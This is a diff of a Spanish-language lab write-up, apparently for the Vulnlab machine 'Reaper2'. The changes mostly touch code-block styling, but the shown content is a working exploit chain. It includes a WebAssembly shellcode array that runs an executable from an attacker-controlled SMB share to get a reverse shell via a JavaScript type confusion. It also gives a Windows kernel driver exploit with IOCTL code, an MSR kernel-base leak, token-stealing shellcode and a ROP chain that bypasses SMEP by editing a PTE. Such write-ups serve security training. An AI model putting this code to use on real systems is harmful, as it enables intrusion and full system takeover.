class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 139</span><span class="p">,</span><span class="mi"> 88</span><span class="p">,</span><span class="mi"> 32</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 185</span><span class="p">,</span><span class="mi"> 128</span><span class="p">,</span><span class="mi"> 18</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 7</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 1</span><span class="p">,</span><span class="mi"> 203</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 104</span><span class="p">,</span><span class="mi"> 46</span><span class="p">,</span><span class="mi"> 101</span><span class="p">,</span><span class="mi"> 120</span><span class="p">,</span><span class="mi"> 101</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 49</span><span class="p">,</span><span class="mi"> 192</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 184</span><span class="p">,</span><span class="mi"> 97</span><span class="p">,</span><span class="mi"> 114</span><span class="p">,</span><span class="mi"> 101</span><span class="p">,</span><span class="mi"> 100</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 193</span><span class="p">,</span><span class="mi"> 224</span><span class="p">,</span><span class="mi"> 32</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 13</span><span class="p">,</span><span class="mi"> 114</span><span class="p">,</span><span class="mi"> 92</span><span class="p">,</span><span class="mi"> 115</span><span class="p">,</span><span class="mi"> 104</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 80</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 184</span><span class="p">,</span><span class="mi"> 92</span><span class="p">,</span><span class="mi"> 117</span><span class="p">,</span><span class="mi"> 115</span><span class="p">,</span><span class="mi"> 101</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 193</span><span class="p">,</span><span class="mi"> 224</span><span class="p">,</span><span class="mi"> 32</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 13</span><span class="p">,</span><span class="mi"> 46</span><span class="p">,</span><span class="mi"> 49</span><span class="p">,</span><span class="mi"> 48</span><span class="p">,</span><span class="mi"> 48</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 80</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 184</span><span class="p">,</span><span class="mi"> 46</span><span class="p">,</span><span class="mi"> 56</span><span class="p">,</span><span class="mi"> 46</span><span class="p">,</span><span class="mi"> 48</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 12</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 193</span><span class="p">,</span><span class="mi"> 224</span><span class="p">,</span><span class="mi"> 32</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 15</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 13</span><span class="p">,</span><span class="mi"> 92</span><span class="p">,</span><span class="mi"> 92</span><span class="p">,</span><span class="mi"> 49</span><span class="p">,</span><span class="mi"> 48</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 15</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 80</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 144</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 15</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 137</span><span class="p">,</span><span class="mi"> 225</span><span class="p">,</span><span class="mi"> 106</span><span class="p">,</span><span class="mi"> 5</span><span class="p">,</span><span class="mi"> 90</span><span class="p">,</span><span class="mi"> 235</span><span class="p">,</span><span class="mi"> 15</span><span class="p">,</span><span class="mi"> 68</span><span class="p">,</span><span class="mi"> 72</span><span class="p">,</span><span class="mi"> 131</span><span class="p">,</span><span class="mi"> 236</span><span class="p">,</span><span class="mi"> 48</span><span class="p">,</span><span class="mi"> 255</span><span class="p">,</span><span class="mi"> 211</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 15</span><span class="p">,</span><span class="mi"> 11</span><span class="p">]);
 
 </span><span class="no">let</span><span class="p"> wasmModule</span><span class="o"> = new</span><span class="p"> WebAssembly.Module(wasmCode);
@@ -1000,7 +999,7 @@ main(); </span><span class="c1">// execute shellcode</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al llamar a la función <code class="language-plaintext highlighter-rouge">main</code> sabemos que se ejecuta el shellcode y eventualmente llega al <code class="language-plaintext highlighter-rouge">WinExec</code> que ejecutará un archivo <code class="language-plaintext highlighter-rouge">exe</code> cargado desde un recurso smb.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp kernel32!WinExec
 breakpoint 0 redefined
 
@@ -1017,7 +1016,7 @@ rdx=0000000000000005</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El exploit final a través un <code class="language-plaintext highlighter-rouge">type confusion</code> nos da una primitiva de escritura que nos permite sobrescribir la <code class="language-plaintext highlighter-rouge">jump_table_start</code> con la dirección del shellcode que cargará el archivo <code class="language-plaintext highlighter-rouge">exe</code> del recurso smb que controlamos y ejecutará una reverse shell.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="js"><div class="highlight"><pre class="highlight">
 <code><span class="no">let </span><span class="p">fi_buf</span><span class="o"> = new</span><span class="na"> ArrayBuffer</span><span class="p">(</span><span class="mi">8</span><span class="p">);
 </span><span class="no">let</span><span class="p"> f_buf</span><span class="o"> = new</span><span class="na"> Float64Array</span><span class="p">(fi_buf);
 </span><span class="no">let</span><span class="p"> i_buf</span><span class="o"> = new</span><span class="na"> BigUint64Array</span><span class="p">(fi_buf);
@@ -1173,7 +1172,7 @@ C:\></span>
 <br><h3 class="post-title">Shell - system</h3><br>
 
 <p class="plain-text">En <code class="language-plaintext highlighter-rouge">C:\dev</code> podemos encontrar un controlador <code class="language-plaintext highlighter-rouge">Reaper.sys</code>, probablemente sea para la escalada asi que lo descargamos igual que el <code class="language-plaintext highlighter-rouge">ntoskrnl.exe</code> para calcular offsets.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\dev> </span><span class="am">dir</span><span class="p">
  Volume in drive C has no label.
  Volume Serial Number is DC77-4AA2
@@ -1213,7 +1212,7 @@ C:\dev></span>
 <a href="/vulnlab/reaper2/9.png" target="_blank"><div><p><img src="/vulnlab/reaper2/9.png"></p></div></a>
 
 <p class="plain-text">Podemos definirlo en <code class="language-plaintext highlighter-rouge">C</code> como una estructura donde los primeros <code class="language-plaintext highlighter-rouge">3</code> valores son <code class="language-plaintext highlighter-rouge">dwords</code>, luego un <code class="language-plaintext highlighter-rouge">dword</code> sin usar y finalmente las direcciones con sus tamaños.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">typedef struct</span><span class="p"> ReaperData {
     </span><span class="na">DWORD</span><span class="p"> Magic;
     </span><span class="na">DWORD</span><span class="p"> ThreadId;
@@ -1238,7 +1237,7 @@ C:\dev></span>
 <a href="/vulnlab/reaper2/15.png" target="_blank"><div><p><img src="/vulnlab/reaper2/15.png"></p></div></a>
 
 <p class="plain-text">Entonces, tenemos <code class="language-plaintext highlighter-rouge">3</code> códigos ioctl, <code class="language-plaintext highlighter-rouge">2</code> de ellos para asignar y liberar un bloque de memoria, otro nos permite leer un registro <code class="language-plaintext highlighter-rouge">MSR</code> y otro ejecutar cualquier dirección.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define</span><span class="na"> IOCTL_EXEC</span><span class="mi"> 0x8000200b
 </span><span class="o">#define</span><span class="na"> IOCTL_FREE</span><span class="mi"> 0x80002007
 </span><span class="o">#define</span><span class="na"> IOCTL_ALLOC</span><span class="mi"> 0x80002003
@@ -1246,7 +1245,7 @@ C:\dev></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">ExecuteAddress</code> nos permite ejecutar una dirección, el primer valor es <code class="language-plaintext highlighter-rouge">Magic</code> que necesitamos para cumplir la condición, a <code class="language-plaintext highlighter-rouge">ThreadId</code> le pasamos el id actual, el <code class="language-plaintext highlighter-rouge">Priority</code> podemos establecerlo a <code class="language-plaintext highlighter-rouge">0</code> la dirección que se recibe como argumento la pasamos en el campo <code class="language-plaintext highlighter-rouge">ExecAddress</code> y luego de eso llamamos a los <code class="language-plaintext highlighter-rouge">3</code> códigos <code class="language-plaintext highlighter-rouge">ioctl</code> los cuales nos llevarán a la ejecución de esta dirección.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="na">VOID ExecuteAddress</span><span class="p">(</span><span class="na">HANDLE</span><span class="ra"> hDevice</span><span class="p">,</span><span class="na"> QWORD</span><span class="ra"> addr</span><span class="p">) {
     ReaperData userData;
 
@@ -1262,7 +1261,7 @@ C:\dev></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">ReadMSR</code> recibe el registro a leer como argumento que le pasamos en el campo <code class="language-plaintext highlighter-rouge">SrcRegister</code> y en <code class="language-plaintext highlighter-rouge">DstAddress</code> la dirección donde almacenará su valor, si la dirección de destino apunta a la variable <code class="language-plaintext highlighter-rouge">output</code> podemos obtener su valor.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="na">QWORD ReadMSR</span><span class="p">(</span><span class="na">HANDLE</span><span class="ra"> hDevice</span><span class="p">,</span><span class="na"> DWORD</span><span class="ra"> reg</span><span class="p">) {
     </span><span class="na">QWORD</span><span class="p"> output;
     ReaperData userData;
@@ -1282,7 +1281,7 @@ C:\dev></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La función main llama a <code class="language-plaintext highlighter-rouge">ExecuteAddress</code> hacia la dirección <code class="language-plaintext highlighter-rouge">0x4141414141414141</code>, lo ejecutamos y al llegar al <code class="language-plaintext highlighter-rouge">jmp rax</code> intenta saltar a la dirección que le pasamos.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">int</span><span class="na"> main</span><span class="p">() {
     </span><span class="na">HANDLE</span><span class="p"> hDevice</span><span class="o"> =</span><span class="p"> CreateFileA(</span><span class="s">"</span><span class="mi">\\\\</span><span class="s">.</span><span class="mi">\\</span><span class="s">Reaper"</span><span class="p">, GENERIC_READ</span><span class="o"> |</span><span class="p"> GENERIC_WRITE,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">, OPEN_EXISTING,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">);
 
@@ -1296,7 +1295,7 @@ C:\dev></span>
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> bp Reaper + 0x1500
 
 </span><span class="ro">0: kd></span><span class="p"> g
@@ -1309,7 +1308,7 @@ rax=4141414141414141</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El shellcode de <a href="/exploit-development/windows-kernel/kernel-shellcode#token-stealing">token stealing</a> copiará el token del proceso <code class="language-plaintext highlighter-rouge">System</code> hacia el proceso actual, antes de ejecutar el <code class="language-plaintext highlighter-rouge">ret</code> restauraremos el stack desde el registro <code class="language-plaintext highlighter-rouge">rdx</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="na">BYTE</span><span class="p"> tokenStealing[</span><span class="mi">64</span><span class="p">] </span><span class="o">=</span><span class="p"> {
     </span><span class="mi">0x65</span><span class="p">,</span><span class="mi"> 0x48</span><span class="p">,</span><span class="mi"> 0x8b</span><span class="p">,</span><span class="mi"> 0x04</span><span class="p">,</span><span class="mi"> 0x25</span><span class="p">,</span><span class="mi"> 0x88</span><span class="p">,</span><span class="mi"> 0x01</span><span class="p">,</span><span class="mi"> 0x00</span><span class="p">,</span><span class="mi"> 0x00</span><span class="p">,</span><span class="c1"> // mov rax, [gs:0x188]              ; $rax = _KTHREAD</span><span class="p">
     </span><span class="mi">0x48</span><span class="p">,</span><span class="mi"> 0x8b</span><span class="p">,</span><span class="mi"> 0x80</span><span class="p">,</span><span class="mi"> 0xb8</span><span class="p">,</span><span class="mi"> 0x00</span><span class="p">,</span><span class="mi"> 0x00</span><span class="p">,</span><span class="mi"> 0x00</span><span class="p">,</span><span class="c1">             // mov rax, [rax + 0xb8]            ; $rax = _EPROCESS</span><span class="p">
@@ -1331,7 +1330,7 @@ RtlCopyMemory(shellcode, tokenStealing, </span><span class="o">sizeof</span><spa
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo debido a la protección <code class="language-plaintext highlighter-rouge">SMEP</code> no podemos retornar a una dirección en memoria de usuario, para ello necesitamos hacer <code class="language-plaintext highlighter-rouge">rop</code> y para ello la base del kernel, lo más sencillo seria usar <code class="language-plaintext highlighter-rouge">EnumDeviceDrivers</code> pero esto solo funciona en <code class="language-plaintext highlighter-rouge">Medium</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="na">QWORD</span><span class="na"> GetKernelBase</span><span class="p">() {
     </span><span class="na">LPVOID</span><span class="p"> drivers[</span><span class="mi">1024</span><span class="p">];
     </span><span class="na">DWORD</span><span class="p"> cbNeeded;
@@ -1342,7 +1341,7 @@ RtlCopyMemory(shellcode, tokenStealing, </span><span class="o">sizeof</span><spa
 </code></pre></div></div><br>
 
 <p class="plain-text">Esto no funcionará debido a que la shell de <code class="language-plaintext highlighter-rouge">www</code> está en un nivel de integridad <code class="language-plaintext highlighter-rouge">Low</code>, por lo que no tenemos privilegios obtener la base de los módulos de esta forma.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\dev> </span><span class="am">whoami</span><span class="p"> /groups |</span><span class="am"> findstr</span><span class="p"> Label
 
 Mandatory Label\Low Mandatory Level Label            S-1-16-4096
@@ -1351,18 +1350,18 @@ C:\dev></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La lectura de registros <code class="language-plaintext highlighter-rouge">MSR</code> nos servirá en esto, el registro <a href="https://wiki.osdev.org/SYSENTER#Registers_2">LSTAR</a> siempre apunta a la dirección de la función <code class="language-plaintext highlighter-rouge">KiSystemCall64</code> que está en el módulo <code class="language-plaintext highlighter-rouge">nt</code>, si leemos su contenido y restamos el offset podemos obtener la dirección base del kernel.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> ? nt!KiSystemCall64 - nt
 Evaluate expression: 4416448 = 00000000`004363c0</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define </span><span class="na">REGISTER_LSTAR</span><span class="mi"> 0xC0000082
 </span><span class="o">#define</span><span class="na"> OFFSET_KiSystemCall64</span><span class="mi"> 0x4363c0</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para ello podemos llamar a la función <code class="language-plaintext highlighter-rouge">ReadMSR</code> para leer el contenido del registro <code class="language-plaintext highlighter-rouge">LSTAR</code>, restamos el offset y esto nos permite mostrar la dirección base del kernel.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">int</span><span class="na"> main</span><span class="p">() {
     </span><span class="na">HANDLE</span><span class="p"> hDevice</span><span class="o"> =</span><span class="p"> CreateFileA(</span><span class="s">"</span><span class="mi">\\\\</span><span class="s">.</span><span class="mi">\\</span><span class="s">Reaper"</span><span class="p">, GENERIC_READ</span><span class="o"> |</span><span class="p"> GENERIC_WRITE,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">, OPEN_EXISTING,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">);
 
@@ -1379,7 +1378,7 @@ Evaluate expression: 4416448 = 00000000`004363c0</span>
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\user\Desktop> </span><span class="am">.\exploit.exe</span><span class="p">
 [*] Kenel Base: 0xfffff80630808000
 PS C:\Users\user\Desktop></span>
@@ -1400,7 +1399,7 @@ PS C:\Users\user\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya que tenemos un lugar a donde retornar usamos <code class="language-plaintext highlighter-rouge">VirtualAlloc</code> para reservar un espacio en memoria de usuario donde escribiremos algunos qwords, luego usamos <code class="language-plaintext highlighter-rouge">VirtualLock</code> para bloquearlo evitando un <code class="language-plaintext highlighter-rouge">BSOD</code> y ejecutamos el stack pivot.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">int</span><span class="na"> main</span><span class="p">() {
     </span><span class="na">HANDLE</span><span class="p"> hDevice</span><span class="o"> =</span><span class="p"> CreateFileA(</span><span class="s">"</span><span class="mi">\\\\</span><span class="s">.</span><span class="mi">\\</span><span class="s">Reaper"</span><span class="p">, GENERIC_READ</span><span class="o"> |</span><span class="p"> GENERIC_WRITE,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">, OPEN_EXISTING,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">);
 
@@ -1427,7 +1426,7 @@ PS C:\Users\user\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Establecemos un breakpoint en el gadget del pivot, al llegar ahí y avanzar hasta el <code class="language-plaintext highlighter-rouge">ret</code> el registro <code class="language-plaintext highlighter-rouge">rsp</code> deberia apuntar a memoria de usuario en <code class="language-plaintext highlighter-rouge">0x48000028</code> y al retornar lo hará a los qwords que escribimos, podemos escribir un <code class="language-plaintext highlighter-rouge">ropchain</code> ahí.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> bp nt + 0x2c45c0
 
 </span><span class="ro">0: kd></span><span class="p"> g
@@ -1459,20 +1458,20 @@ rsp=0000000048000028
 <a href="/vulnlab/reaper2/14.png" target="_blank"><div><p><img src="/vulnlab/reaper2/14.png"></p></div></a>
 
 <p class="plain-text">Guardamos en el registro <code class="language-plaintext highlighter-rouge">rcx</code> el argumento para <code class="language-plaintext highlighter-rouge">GetMiPteAddress</code> la dirección de la memoria reservada para el shellcode, esto retornará la <code class="language-plaintext highlighter-rouge">PTE</code> de esa página.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">*</span><span class="p">rop</span><span class="o">++ =</span><span class="p"> kernelBase </span><span class="o">+</span><span class="mi"> 0x2084f6</span><span class="p">;</span><span class="c1"> // pop rcx; ret;
 </span><span class="o">*</span><span class="p">rop</span><span class="o">++ =</span><span class="p"> (</span><span class="na">QWORD</span><span class="p">) shellcode;</span><span class="c1">     // Token Stealing
 </span><span class="o">*</span><span class="p">rop</span><span class="o">++ =</span><span class="p"> kernelBase</span><span class="o"> +</span><span class="mi"> 0x31e2c4</span><span class="c1">; // MiGetPteAddress</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Como estamos modificando las tablas de paginación, usaremos el gadget <code class="language-plaintext highlighter-rouge">wbinvd</code> para invalidar las <code class="language-plaintext highlighter-rouge">TLB</code> y carga de nuevo las tablas evitando así un posible <code class="language-plaintext highlighter-rouge">BSOD</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">*</span><span class="p">rop</span><span class="o">++ =</span><span class="p"> kernelBase</span><span class="o"> +</span><span class="mi"> 0x38b490</span><span class="p">;</span><span class="c1"> // wbinvd; ret;
 </span><span class="o">*</span><span class="p">rop</span><span class="o">++ =</span><span class="p"> (</span><span class="na">QWORD</span><span class="p">) shellcode;</span><span class="c1">     // Token Stealing</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Establecemos un breakpoint luego de la llamada en el <code class="language-plaintext highlighter-rouge">wbinvd; ret;</code> luego de este gadget en el stack debería encontrarse el qword de nuestro shellcode a ejecutar.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> bp nt + 0x386660
 
 </span><span class="ro">0: kd></span><span class="p"> g
@@ -1492,7 +1491,7 @@ fffff806`23b86660 0f09            wbinvd
 </code></pre></div></div><br>
 
 <p class="plain-text">El valor de retorno en <code class="language-plaintext highlighter-rouge">rax</code> de la función es la dirección de la <code class="language-plaintext highlighter-rouge">PTE</code> de esa página, podemos ver una <code class="language-plaintext highlighter-rouge">U</code> que indica que la página pertenece a un espacio de usuario.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> dqs rax L1
 ffffb981`3d2dc280  00000000`a5ad5867
 
@@ -1504,7 +1503,7 @@ pfn a065f     ---DA--UWEV  pfn a3a60     ---DA--UWEV  pfn a377e     ---DA--UWEV 
 </code></pre></div></div><br>
 
 <p class="plain-text">El único byte que se mantiene constante es el <code class="language-plaintext highlighter-rouge">0x67</code>, si lo convertimos a formato binario podemos saber cuales de los <code class="language-plaintext highlighter-rouge">8</code> bits están encendidos o apagados.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> db rax L8
 ffffb981`3d2dc280  67 58 ad a5 00 00 00 00                          gX......
 
@@ -1525,7 +1524,7 @@ Evaluate expression:
 <a href="/vulnlab/reaper2/17.png" target="_blank"><div><p><img src="/vulnlab/reaper2/17.png"></p></div></a>
 
 <p class="plain-text">Si deshabiitamos el bit <code class="language-plaintext highlighter-rouge">2</code> indicará que la página no se podrá acceder desde modo de usuario sino solo por kernel, podemos ver que el byte cambia el valor a <code class="language-plaintext highlighter-rouge">0x63</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> ? 0y01100111
 Evaluate expression: 103 = 00000000`00000067
 
@@ -1534,7 +1533,7 @@ Evaluate expression: 99 = 00000000`00000063</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestra cadena <code class="language-plaintext highlighter-rouge">rop</code> evita la protección <code class="language-plaintext highlighter-rouge">SMEP</code> obteniendo la <code class="language-plaintext highlighter-rouge">PTE</code> de la página en donde se encuentra el shelcode, modifica el byte deshabilitando el bit <code class="language-plaintext highlighter-rouge">2</code> de <code class="language-plaintext highlighter-rouge">U/S</code>, luego sobrescribe la <code class="language-plaintext highlighter-rouge">PTE</code> con el nuevo valor, invalida la caché y salta al shellcode.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">*</span><span class="p">rop</span><span class="o">++ =</span><span class="p"> kernelBase</span><span class="o"> +</span><span class="mi"> 0x2084f6</span><span class="p">;</span><span class="c1"> // pop rcx; ret;
 </span><span class="o">*</span><span class="p">rop</span><span class="o">++ =</span><span class="p"> (</span><span class="na">QWORD</span><span class="p">) shellcode;</span><span class="c1">     // Token Stealing
 </span><span class="o">*</span><span class="p">rop</span><span class="o">++ =</span><span class="p"> kernelBase</span><span class="o"> +</span><span class="mi"> 0x31e2c4</span><span class="p">;</span><span class="c1"> // MiGetPteAddress
@@ -1546,7 +1545,7 @@ Evaluate expression: 99 = 00000000`00000063</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Establecemos un breakpoint luego de la cadena <code class="language-plaintext highlighter-rouge">rop</code>, podemos ver que el primer byte de la <code class="language-plaintext highlighter-rouge">PTE</code> se ha modificado a <code class="language-plaintext highlighter-rouge">0x63</code> deshabilitando el bit <code class="language-plaintext highlighter-rouge">2</code> de <code class="language-plaintext highlighter-rouge">U/S</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
